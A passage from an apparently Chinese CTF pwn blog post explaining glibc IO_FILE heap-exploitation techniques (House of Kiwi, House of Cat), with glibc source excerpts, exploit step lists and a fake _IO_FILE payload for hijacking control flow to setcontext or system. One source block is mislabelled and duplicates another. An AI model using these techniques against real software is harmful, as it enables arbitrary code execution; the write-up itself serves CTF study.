class="line">(<span class="type">void</span>) __fxprintf (<span class="literal">NULL</span>, <span class="string">&quot;%s%s%s:%u: %s%sAssertion `%s&#x27; failed.\n&quot;</span>,</span><br><span class="line">           __progname, __progname[<span class="number">0</span>] ? <span class="string">&quot;: &quot;</span> : <span class="string">&quot;&quot;</span>,</span><br><span class="line">           file, line,</span><br><span class="line">           function ? function : <span class="string">&quot;&quot;</span>, function ? <span class="string">&quot;: &quot;</span> : <span class="string">&quot;&quot;</span>,</span><br><span class="line">           assertion);</span><br><span class="line">fflush (<span class="built_in">stderr</span>);</span><br><span class="line"><span class="built_in">abort</span> ();</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><font style="color:#585A5A;">__fxprintf 打印错误信息：一般来说其输出格式相当严谨  [程序名]: [文件名]:[行号]: [函数名]: Assertion [断言内容] failed \n</font></li>
+<li><font style="color:#585A5A;">fflush(stderr)  刷新标准错误流：它强制清空 stderr（标准错误流）的缓冲区，确保刚刚生成的错误信息能够立刻显示在终端或写入日志文件，避免因为程序突然死亡而导致报错信息丢失。  </font></li>
+<li><font style="color:#585A5A;">about()异常终止程序：调用 abort() 触发 SIGABRT 信号，程序被操作系统被终止。</font></li>
+</ul>
+<p>从源码当中我们可以看到函数调用了 fflush(stderr)函数，该函数调用后会调用 _IO_file_jumps 中的 sync 指针</p>
+<p>这个指针在<code>_IO_file_jumps</code>偏移为0x60的位置，那么将这个指针进行劫持，就能达到我们想要的目的，如果题目禁用了execve的话，可以考虑通过 setcontext 来实现栈迁移</p>
+<p>我们看一下 SetContext 函数：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line">.text:<span class="number">0000000000053066</span>                 ldmxcsr dword ptr [rdx+<span class="number">1</span>C0h]</span><br><span class="line">.text:<span class="number">000000000005306</span>D                 mov     rsp, [rdx+<span class="number">0</span>A0h]          <span class="comment">//这里将rdx+0xa0的值赋值给了rsp，也就是我们控制了rdx就控制了rsp</span></span><br><span class="line">.text:<span class="number">0000000000053074</span>                 mov     rbx, [rdx+<span class="number">80</span>h]</span><br><span class="line">.text:<span class="number">000000000005307B</span>                 mov     rbp, [rdx+<span class="number">78</span>h]</span><br><span class="line">.text:<span class="number">000000000005307F</span>                 mov     r12, [rdx+<span class="number">48</span>h]</span><br><span class="line">.text:<span class="number">0000000000053083</span>                 mov     r13, [rdx+<span class="number">50</span>h]</span><br><span class="line">.text:<span class="number">0000000000053087</span>                 mov     r14, [rdx+<span class="number">58</span>h]</span><br><span class="line">.text:<span class="number">000000000005308B</span>                 mov     r15, [rdx+<span class="number">60</span>h]</span><br><span class="line">.text:<span class="number">000000000005308F</span>                 test    dword ptr fs:<span class="number">48</span>h, <span class="number">2</span></span><br><span class="line">.text:<span class="number">000000000005309B</span>                 jz      loc_53156</span><br><span class="line">.text:<span class="number">00000000000530</span>A1                 mov     rsi, [rdx+<span class="number">3</span>A8h]</span><br><span class="line">.text:<span class="number">00000000000530</span>A8                 mov     rdi, rsi</span><br><span class="line">.text:<span class="number">00000000000530</span>AB                 mov     rcx, [rdx+<span class="number">3B</span>0h]</span><br><span class="line">.text:<span class="number">00000000000530B</span>2                 cmp     rcx, fs:<span class="number">78</span>h</span><br><span class="line">.text:<span class="number">00000000000530B</span>B                 jz      <span class="type">short</span> loc_530F5</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<h4 id="kiwi利用方法总结"><a href="#kiwi利用方法总结" class="headerlink" title="kiwi利用方法总结"></a>kiwi利用方法总结</h4><p>1.拿shell</p>
+<pre><code>能够达成任意已知地址写，想办法控制_IO_file_jumps中的__sync指针,修改__sync指针为one_gadget
+
+控制top_chunk的size位的大小并将prev_inuse置为0
+
+申请一个比我们修改后的top_chunk的size大的chunk块，就可以触发__malloc_assert
+</code></pre>
+<p>2.打ORW</p>
+<pre><code>能够达成任意已知地址写，来想办法控制_IO_file_jumps中的__sync指针为setcontext+61
+
+在可控空间中布置ROP(一般是堆块中布置)
+
+控制_IO_helper_jumps+0xa0和_IO_helper_jumps+0xa8分别为ROP地址和ret地址
+
+控制top_chunk的size位的大小并将prev_inuse置为0
+
+申请一个比我们修改后的top_chunk的size大的chunk块，就可以触发__malloc_assert
+</code></pre>
+<h4 id="举个例子：nepctf-2021-NULL-FXCK"><a href="#举个例子：nepctf-2021-NULL-FXCK" class="headerlink" title="举个例子：nepctf-2021 NULL_FXCK"></a>举个例子：nepctf-2021 NULL_FXCK</h4><ol>
+<li>利用非法 topchunk 触发 __malloc_assert()</li>
+</ol>
+<h3 id="House-Of-Cat："><a href="#House-Of-Cat：" class="headerlink" title="House Of Cat："></a>House Of Cat：</h3><h4 id="House-Of-Cat-的利用背景："><a href="#House-Of-Cat-的利用背景：" class="headerlink" title="House Of Cat 的利用背景："></a>House Of Cat 的利用背景：</h4><p>House of Cat 被广泛使用，主要是因为它可以解决传统 FSOP 在某些苛刻题目环境下面临的限制：</p>
+<ol>
+<li><strong>应对极端的长度限制与堆块大小限制</strong> House of Apple 2 虽然强大，但通常需要走 <code>_IO_wfile_overflow</code> 或 <code>underflow</code> 逻辑，这要求攻击者在堆上伪造相对完整的 <code>_IO_FILE</code> 结构体以及它所指向的 <code>_wide_data</code> 结构体（通常需要连续控制 0xe0 字节以上的内存）。而 <strong>House of Cat <strong>将执行流劫持的目标转移到了 <code>_IO_switch_to_wget_mode</code> 函数（通过 <code>_IO_wfile_seekoff</code> 触发）。由于该函数内部对 <code>_wide_data</code> 的校验逻辑极为宽松，攻击者</strong>完全不需要伪造一整个完整的 <strong><code>**_wide_data**</code></strong> 结构体</strong>。在写入长度受限时，只需让 <code>_wide_data</code> 指针指向一个可控且带有特定残余数据的堆地址，即可绕过检查。</li>
+<li><strong>与 Largebin Attack 的完美协同</strong> 在现代高难度 PWN 题中，漏洞往往只能提供单次地址的任意写（例如利用 Largebin Attack 将一个堆地址写入目标内存）。 House of Cat 的核心思路就是利用 Largebin Attack 的这一特性，直接将 <code>stderr</code> 等文件流结构体中的 <code>_wide_data</code> 指针（<code>[rdi+0xa0]</code>）覆盖为受控的堆块地址。因为 <code>_IO_switch_to_wget_mode</code> 内部只需要满足 <code>_wide_data-&gt;_IO_write_ptr &gt; _wide_data-&gt;_IO_write_base</code> 即可继续执行并触发虚函数调用，Largebin Attack 写入的堆指针刚好能被利用来满足这一相对大小的比较条件，从而实现执行流劫持。</li>
+<li><strong>规避繁杂的 IO 状态校验</strong> 传统的 <code>_IO_FILE</code> 利用链在触发 call 之前，需要绕过 <code>_flags</code>、<code>_mode</code> 等诸多严格的流状态校验。而 House of Cat 另辟蹊径，其执行路径上的条件判断极少，大大降低了构造 Fake Chunk 的精细度要求，提高了 exploit 的稳定性和容错率。</li>
+</ol>
+<h4 id="House-of-cat-大致利用范围："><a href="#House-of-cat-大致利用范围：" class="headerlink" title="House of cat 大致利用范围："></a>House of cat 大致利用范围：</h4><p>一般来说 house of cat 的利用范围大致为 glibc 2.34 - glibc 2.38+ 原因归根结底还是 glibc-2.34 去除 hook</p>
+<h4 id="House-of-cat-利用原理："><a href="#House-of-cat-利用原理：" class="headerlink" title="House of cat 利用原理："></a>House of cat 利用原理：</h4><p><code>house of apple2</code> 和 <code>house of cat</code> 利用的大致思想是一样的（都是通过 <code>wide_data-&gt;wide_vtable</code> 中的函数指针进行的跳转。而 house of apple2 需要利用 exit()函数在最后触发攻击，假如题目中不存在 exit 函数，那就需要通过 <code>malloc_assert</code> 来触发最后的攻击，而 house of cat 就是通过这样的方式触发的攻击。</p>
+<h5 id="触发-malloc-assert："><a href="#触发-malloc-assert：" class="headerlink" title="触发 malloc_assert："></a>触发 malloc_assert：</h5><p>触发 malloc_assert 的方式和 house of kiwi 的方式相似，都是利用篡改 top_chunk 的 size 导致 sysmalloc 函数检查 top_chunk 时候发现大小不合法触发 malloc_assert 断言并终止程序。</p>
+<p><code>house of kiwi：&lt;!-- 这是一个链接，标题为：https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/HouseOfKiwi/index/ --&gt; [https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/HouseOfKiwi/index/](https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/HouseOfKiwi/index/)</code></p>
+<p>__malloc_assert 在 2.35 的 glibc 中源码如下：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">static void</span><br><span class="line">__malloc_assert (const char *assertion, const char *file, unsigned <span class="built_in">int</span> line,</span><br><span class="line">		 const char *function)</span><br><span class="line">&#123;</span><br><span class="line">  (void) __fxprintf (NULL, <span class="string">&quot;%s%s%s:%u: %s%sAssertion `%s&#x27; failed.\n&quot;</span>,</span><br><span class="line">		     __progname, __progname[<span class="number">0</span>] ? <span class="string">&quot;: &quot;</span> : <span class="string">&quot;&quot;</span>,</span><br><span class="line">		     file, line,</span><br><span class="line">		     function ? function : <span class="string">&quot;&quot;</span>, function ? <span class="string">&quot;: &quot;</span> : <span class="string">&quot;&quot;</span>,</span><br><span class="line">		     assertion);</span><br><span class="line">  fflush (stderr);</span><br><span class="line">  abort ();</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>这里有这样一条执行链 <code>__malloc_assert-&gt; __fxprintf-&gt;__vfxprintf-&gt;locked_vfxprintf-&gt;__vfprintf_internal-&gt;_IO_file_xsputn</code></p>
+<p>最后触发的 <code>_IO_file_xsputn</code> 是通过 vtable 中的函数指针来触发的，我们想要去劫持的话，首先将 <code>_IO_2_1_stderr</code> 结构体中的 vtable 改成 <code>_IO_wfile_jumps+0x10</code> 的地址（加 0x10 的原因是 <code>_IO_file_xsputn</code> 的地址在<code>_IO_file_jumps</code> 中比 <code>IO_file_seekoff</code> 的地址低 0x10 个字节），这样原本跳转执行 <code>_IO_file_xsputn</code> 时，实际上执行的是 <code>_IO_wfile_seekoff</code> 如下图</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/010.png"></p>
+<p>_IO_wfile_seekoff 函数源码如下</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line">_IO_wfile_seekoff (FILE *fp, off64_t offset, <span class="built_in">int</span> <span class="built_in">dir</span>, <span class="built_in">int</span> mode)</span><br><span class="line">&#123;</span><br><span class="line">  off64_t result;</span><br><span class="line">  off64_t delta, new_offset;</span><br><span class="line">  long <span class="built_in">int</span> count;</span><br><span class="line"></span><br><span class="line">  <span class="keyword">if</span> (mode == <span class="number">0</span>)</span><br><span class="line">    <span class="keyword">return</span> do_ftell_wide (fp);</span><br><span class="line">......</span><br><span class="line"></span><br><span class="line">  <span class="built_in">bool</span> was_writing = ((fp-&gt;_wide_data-&gt;_IO_write_ptr</span><br><span class="line">		       &gt; fp-&gt;_wide_data-&gt;_IO_write_base)</span><br><span class="line">		      || _IO_in_put_mode (fp));</span><br><span class="line"></span><br><span class="line">  <span class="keyword">if</span> (was_writing &amp;&amp; _IO_switch_to_wget_mode (fp))</span><br><span class="line">    <span class="keyword">return</span> WEOF;</span><br><span class="line">......</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>我们执行 <code>_IO_wfile_seekoff</code> 函数的目的就是为了触发 <code>_IO_switch_to_wget_mode</code> 函数</p>
+<p><code>_IO_switch_to_wget_mode</code> 函数源码如下</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line">_IO_wfile_seekoff (FILE *fp, off64_t offset, <span class="built_in">int</span> <span class="built_in">dir</span>, <span class="built_in">int</span> mode)</span><br><span class="line">&#123;</span><br><span class="line">  off64_t result;</span><br><span class="line">  off64_t delta, new_offset;</span><br><span class="line">  long <span class="built_in">int</span> count;</span><br><span class="line"></span><br><span class="line">  <span class="keyword">if</span> (mode == <span class="number">0</span>)</span><br><span class="line">    <span class="keyword">return</span> do_ftell_wide (fp);</span><br><span class="line">......</span><br><span class="line"></span><br><span class="line">  <span class="built_in">bool</span> was_writing = ((fp-&gt;_wide_data-&gt;_IO_write_ptr</span><br><span class="line">		       &gt; fp-&gt;_wide_data-&gt;_IO_write_base)</span><br><span class="line">		      || _IO_in_put_mode (fp));</span><br><span class="line"></span><br><span class="line">  <span class="keyword">if</span> (was_writing &amp;&amp; _IO_switch_to_wget_mode (fp))</span><br><span class="line">    <span class="keyword">return</span> WEOF;</span><br><span class="line">......</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>执行 <code>_IO_switch_to_wget_mode</code> 函数的目的就是为了触发 <code>_IO_WOVERFLOW</code> ,因为这个 <code>_IO_WOVERFLOW</code> 函数是通过 <code>_wide_data-&gt;_wide_vtable</code> 中所存放的函数指针进行跳转的， <code>_wide_vtable</code> 是我们可控的，从而在这里可以劫持程序的执行流。</p>
+<p>想触发最后的 <code>_IO_WOVERFLOW</code> ，需要满足 <code>fp-&gt;_wide_data</code>-&gt;<code>_IO_write_ptr</code> -&gt; <code>fp-&gt;_wide_data</code>-&gt;<code>_IO_write_base</code> 这个条件。</p>
+<p>剩下的利用方法就与 house of apple 2 无异了 ^_^</p>
+<h4 id="例：-强网杯2022-house-of-cat"><a href="#例：-强网杯2022-house-of-cat" class="headerlink" title="例：[强网杯2022]house_of_cat"></a>例：[强网杯2022]house_of_cat</h4><p>在 glibc 2.35 中存在 _IO_vtable_check 机制，vtable 必须落在 glibc 合法的 __io_vtables 节区内。</p>
+<p>House of Cat 的核心创新点在于：将 vtable 伪造成合法的 _IO_wfile_jumps</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">fake_IO_FILE = flat(&#123;</span><br><span class="line">    <span class="number">0x30</span>: p64(<span class="number">1</span>) + p64(<span class="number">0</span>),                  <span class="comment"># _IO_write_ptr, _IO_write_base</span></span><br><span class="line">    <span class="number">0x40</span>: p64(fake_io_addr + <span class="number">0xb0</span>),         <span class="comment"># _IO_backup_base</span></span><br><span class="line">    <span class="number">0x48</span>: p64(setcontext + <span class="number">0x3d</span>),           <span class="comment"># _IO_save_end</span></span><br><span class="line">    <span class="number">0x58</span>: p64(<span class="number">0</span>),                           <span class="comment"># _chain</span></span><br><span class="line">    <span class="number">0x78</span>: p64(heap_base + <span class="number">0x200</span>),           <span class="comment"># _lock</span></span><br><span class="line">    <span class="number">0x90</span>: p64(heap_base + <span class="number">0xb30</span>),           <span class="comment"># rax1 (_wide_data)</span></span><br><span class="line">    <span class="number">0xC8</span>: p64(libc_base + <span class="number">0x2160c0</span> + <span class="number">0x10</span>), <span class="comment"># vtable</span></span><br><span class="line">    <span class="number">0x100</span>: p64(fake_io_addr + <span class="number">0x40</span>),        <span class="comment"># rax2+0xe0</span></span><br><span class="line">    <span class="number">0x140</span>: p64(fake_io_addr + <span class="number">0x160</span>),       <span class="comment"># rdx</span></span><br><span class="line">    <span class="number">0x148</span>: p64(pop_rdi + <span class="number">1</span>),                <span class="comment"># Gadget</span></span><br><span class="line">&#125;, filler=<span class="string">b&#x27;\x00&#x27;</span>)</span><br><span class="line">fake_IO_FILE += rop</span><br></pre></td></tr></table></figure>
+
+<ol>
+<li><code>malloc/calloc</code> 无法满足请求 -&gt; <code>sysmalloc</code> 检查 <code>top chunk size</code> 失败</li>
+<li><code>__malloc_assert()</code> 打印错误信息</li>
+<li><code>__fxprintf(NULL, ...)</code> 发现 <code>fp==NULL</code>，自动替换为全局变量 <code>stderr</code></li>
+<li>此时 <code>stderr</code> 已被 <code>Largebin Attack</code> 篡改为堆上的 <code>fake_IO_FILE</code></li>
+<li><code>__vfwprintf_internal(fp, ...) </code>开始格式化字符串，调用<code>_IO_flockfile(fp)</code></li>
+<li><code>_IO_flockfile(fp)</code>-&gt;<code>[0x78]=heap_base+0x200(_lock)</code>，使 lock 指向可读可写且初始为 0 的空间</li>
+<li>然后会检查指针状态，保证<code>_IO_write_ptr</code> &gt;<code> _IO_write_base</code></li>
+<li><code>__vfwprintf_internal</code>在最后会调用<code>_IO_sputn</code> -&gt; <code>__xsputn``(_IO_wfile_jumps + 0x38)</code></li>
+<li><code>__xsputn</code>会校验 <code>vtable</code> 并跳转，也就是<code>vtable+0x38</code>&#x3D;<code>_IO_wfile_jumps+0x38</code>&#x3D;<code>__xsputn</code></li>
+<li>我们篡改原本的 vtable 为<code>_IO_wfile_jumps + 0x10</code>，跳转就会变成<code>(_IO_wfile_jumps+0x38)+0x10</code></li>
+<li><code>(_IO_wfile_jumps+0x38)+0x10</code>&#x3D;<code>_IO_wfile_jumps+0x48</code>&#x3D;<code>_IO_wfile_seekoff</code></li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line">_IO_wfile_jumps 虚表起始地址 (0x2160c0):</span><br><span class="line"></span><br><span class="line">+0x00: 0x0</span><br><span class="line">+0x08: 0x0</span><br><span class="line">+0x10: __GI__IO_wfile_finish</span><br><span class="line">+0x18: _IO_wfile_overflow</span><br><span class="line">+0x20: __GI__IO_wfile_underflow</span><br><span class="line">+0x28: __GI__IO_wfile_uflow</span><br><span class="line">+0x30: __GI__IO_wdefault_pbackfail</span><br><span class="line">+0x38: _IO_wdefault_xsputn        &lt;-- 正常情况：__xsputn 的位置 (+0x38)</span><br><span class="line">+0x40: __GI__IO_wfile_xsgetn</span><br><span class="line">+0x48: _IO_wfile_seekoff          &lt;-- 关键目标：_IO_wfile_seekoff 的位置 (+0x48)</span><br><span class="line">+0x50: _IO_wdefault_seekpos</span><br><span class="line">+0x58: _IO_wfile_setbuf</span><br><span class="line">+0x60: _IO_wfile_sync</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<ol start="12">
+<li>最终实际调用 <code>_IO_wfile_seekoff(fp, ...)</code>， <code>fp-&gt;_wide_data-&gt;_IO_read_ptr</code> &lt; <code>fp-&gt;_wide_data-&gt;_IO_read_end</code> 不成立   </li>
+<li>由于上述结论不成立，进入 else 分支，调用 <code>_IO_switch_to_wget_mode(fp)</code></li>
+<li><code>_IO_switch_to_wget_mode</code>会触发<code>_IO_WOVERFLOW</code>，通过<code>_wide_data-&gt;_wide_vtable</code>，最后依旧通过宽字节跳转到 vtable 指向的<code>0x100: p64(fake_io_addr + 0x40)</code></li>
+<li>最终执行<code>call [_wide_vtable + 0x18]</code>到 <code>setcontext+61</code>，rdi 为<code>fake_io_addr</code></li>
+<li>最后利用 setcontext 执行 ORW 拿到 flag</li>
+</ol>
+<h4 id="例：神之一手："><a href="#例：神之一手：" class="headerlink" title="例：神之一手："></a>例：神之一手：</h4><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"># IO 链: house of cat</span><br><span class="line"><span class="meta">#   exit -&gt; __run_exit_handlers -&gt; _IO_cleanup -&gt; _IO_flush_all_lockp(0)</span></span><br><span class="line">#        -&gt; _IO_OVERFLOW(fp, EOF)</span><br><span class="line"><span class="meta">#             vtable = _IO_wfile_jumps + 0x30，让 __overflow 槽(+0x18)</span></span><br><span class="line">#             错位落到 _IO_wfile_seekoff</span><br><span class="line">#        -&gt; _IO_wfile_seekoff -&gt; _IO_switch_to_wget_mode</span><br><span class="line">#        -&gt; call [wide_data-&gt;_wide_vtable + <span class="number">0x18</span>]   (裸指针, 无 vtable 校验)</span><br><span class="line">#        -&gt; system(fp)，fp 头四字节是 <span class="string">&quot; sh&quot;</span></span><br></pre></td></tr></table></figure>
+
+
+    </div>
+    <footer class="article-footer">
+        <a class="article-category-link" href="/HFTTC.github.io/categories/Notes/" title="Notes" data-aos="zoom-in">Notes</a>
+
+    </footer>
+  </div>
+    <nav id="article-nav" aria-label="Article navigation" data-aos="fade-up">
+      <div class="article-nav-link-wrap left">
+          <img data-src="/HFTTC.github.io/images/ai/covers/ai-cli-agent-workflow.jpg" data-sizes="auto" alt="AI 与网络攻防：用 CLI 组织大模型 Agent 工作流" class="lazyload">
+        <a href="/HFTTC.github.io/2026/12/08/ai-cli-agent-workflow/" aria-label="前一篇: AI 与网络攻防：用 CLI 组织大模型 Agent 工作流" title="前一篇: AI 与网络攻防：用 CLI 组织大模型 Agent 工作流"></a>
+        <div class="article-nav-caption">前一篇</div>
+        <h3 class="article-nav-title">
+            AI 与网络攻防：用 CLI 组织大模型 Agent 工作流
+        </h3>
+      </div>
+    <div class="article-nav-link-wrap right">
+        <img data-src="/HFTTC.github.io/images/pwn/covers/house-of-basic-heap.jpg" data-sizes="auto" alt="House Of 系列之基本堆利用集结" class="lazyload">
+      <a href="/HFTTC.github.io/2026/12/08/house-of-basic-heap/" aria-label="后一篇: House Of 系列之基本堆利用集结"  title="后一篇: House Of 系列之基本堆利用集结"></a>
+      <div class="article-nav-caption">后一篇</div>
+      <h3 class="article-nav-title">
+          House Of 系列之基本堆利用集结
+      </h3>
+    </div>
+  </nav>
+
+</article>
+
+  <section id="comments" data-aos="fade-up">
+    <div class="comment-header">
+        
+      <h2 class="comment-title">说些什么吧！</h2>
+      <div class="comment-selector">
+        <div class="comment-selector-wrap">
+            <div class="selector-item" data-selector="utterances">
+              <span>utterances</span>
+            </div>
+        </div>
+      </div>
+    </div>
+    <div class="comment-content">
+          <div class="comment utterances-comment" data-aos="fade-up"
+            id="utterances-comment">
+          </div>
+    </div>
+  </section>
+
+
+</section>
+        </div>
+        <footer id="footer" aria-label="Site footer">
+  <div style="width: 100%; overflow: hidden">
+    <div class="footer-line"></div>
+  </div>
+  <div id="footer-info">
+    <div>
+      <span class="icon-copyright"></span>
+        2020-2026
+        <span class="footer-info-sep rotate"></span>
+      HFTTC
+    </div>
+      <div>
+        基于&nbsp;<a href="https://hexo.io/" rel="noopener nofollow noreferrer" target="_blank">Hexo</a>&nbsp;
+        Theme.<a href="https://github.com/D-Sketon/hexo-theme-reimu" rel="noopener nofollow noreferrer" target="_blank">Reimu</a>
+      </div>
+      <div>
+        <span class="icon-brush"></span>
+        326.6k
+        &nbsp;|&nbsp;
+        <span class="icon-coffee"></span>
+        26:41
+      </div>
+      <div>
+        <span class="icon-eye"></span>
+        <span id="busuanzi_container_site_pv">总访问量&nbsp;<span id="busuanzi_value_site_pv"></span></span>
+        &nbsp;|&nbsp;
+        <span class="icon-user"></span>
+        <span id="busuanzi_container_site_uv">总访客量&nbsp;<span id="busuanzi_value_site_uv"></span></span>
+      </div>
+  </div>
+</footer>
+
+          <div class="sidebar-top">
+            <div class="sidebar-top-taichi rotate"></div>
+            <div class="arrow-up"></div>
+          </div>
+        <div id="mask" class="hide"></div>
+      </div>
+      <nav id="mobile-nav" aria-label="Mobile navigation">
+  <div class="sidebar-wrap">
+        <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#IO-FILE-%E7%9A%84%E5%9F%BA%E7%A1%80%E7%9F%A5%E8%AF%86"><span class="toc-number">1.</span> <span class="toc-text">_IO_FILE 的基础知识</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#IO-FILE"><span class="toc-number">1.1.</span> <span class="toc-text">_IO_FILE</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#IO-wide-data"><span class="toc-number">1.2.</span> <span class="toc-text">_IO_wide_data</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#IO-jump-t"><span class="toc-number">1.3.</span> <span class="toc-text">_IO_jump_t</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#FSOP%EF%BC%9A"><span class="toc-number">1.4.</span> <span class="toc-text">FSOP：</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#IO-2-1-stdout-%E6%B3%84%E9%9C%B2-libc-base%EF%BC%9A"><span class="toc-number">2.</span> <span class="toc-text">IO_2_1_stdout 泄露 libc_base：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF-%E4%BE%8B-2021%E9%95%BF%E5%9F%8E%E6%9D%AF-K1ng-in-h3Ap-I%EF%BC%9A"><span class="toc-number">2.1.</span> <span class="toc-text">利用背景-例[2021长城杯]K1ng_in_h3Ap_I：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#IO-2-1-stdout"><span class="toc-number">2.1.1.</span> <span class="toc-text">IO_2_1_stdout</span></a></li></ol></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Orange"><span class="toc-number">3.</span> <span class="toc-text">House_Of_Orange</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E8%A6%81%E6%B1%82%EF%BC%9A"><span class="toc-number">3.1.</span> <span class="toc-text">利用要求：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E4%BB%A5houseoforange-hitcon-2016-%E4%B8%BA%E4%BE%8B%EF%BC%8C%E8%AF%B4%E4%B8%80%E4%B8%8B-house-of-orange-%E8%A7%A6%E5%8F%91%E6%B5%81%E7%A8%8B%E2%80%98"><span class="toc-number">3.1.1.</span> <span class="toc-text">以houseoforange_hitcon_2016 为例，说一下 house_of_orange 触发流程‘</span></a></li></ol></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Apple2"><span class="toc-number">4.</span> <span class="toc-text">House_Of_Apple2</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%9D%A1%E4%BB%B6%EF%BC%9A"><span class="toc-number">4.1.</span> <span class="toc-text">利用条件：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%80%9D%E8%B7%AF%EF%BC%9A"><span class="toc-number">4.2.</span> <span class="toc-text">利用思路：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E4%BE%8B-1%EF%BC%9A-LitCTF2024-heap-2-35"><span class="toc-number">4.2.1.</span> <span class="toc-text">例 1：[LitCTF2024]heap-2.35</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#%E4%BE%8B-2%EF%BC%9Aqwbs8-baby-heap"><span class="toc-number">4.2.2.</span> <span class="toc-text">例 2：qwbs8_baby_heap</span></a></li></ol></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Banana%EF%BC%9A"><span class="toc-number">5.</span> <span class="toc-text">House_Of_Banana：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-banana-%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF%EF%BC%9A"><span class="toc-number">5.1.</span> <span class="toc-text">House_of_banana 利用背景：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-banana-%E5%88%A9%E7%94%A8%E6%9D%A1%E4%BB%B6%EF%BC%9A"><span class="toc-number">5.2.</span> <span class="toc-text">House_of_banana 利用条件：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-banana-%E5%88%A9%E7%94%A8%E5%88%86%E6%9E%90%EF%BC%9A"><span class="toc-number">5.3.</span> <span class="toc-text">House_of_banana 利用分析：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#l-info-DT-FINI-ARRAY-%EF%BC%9A"><span class="toc-number">5.4.</span> <span class="toc-text">l_info[DT_FINI_ARRAY]：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" 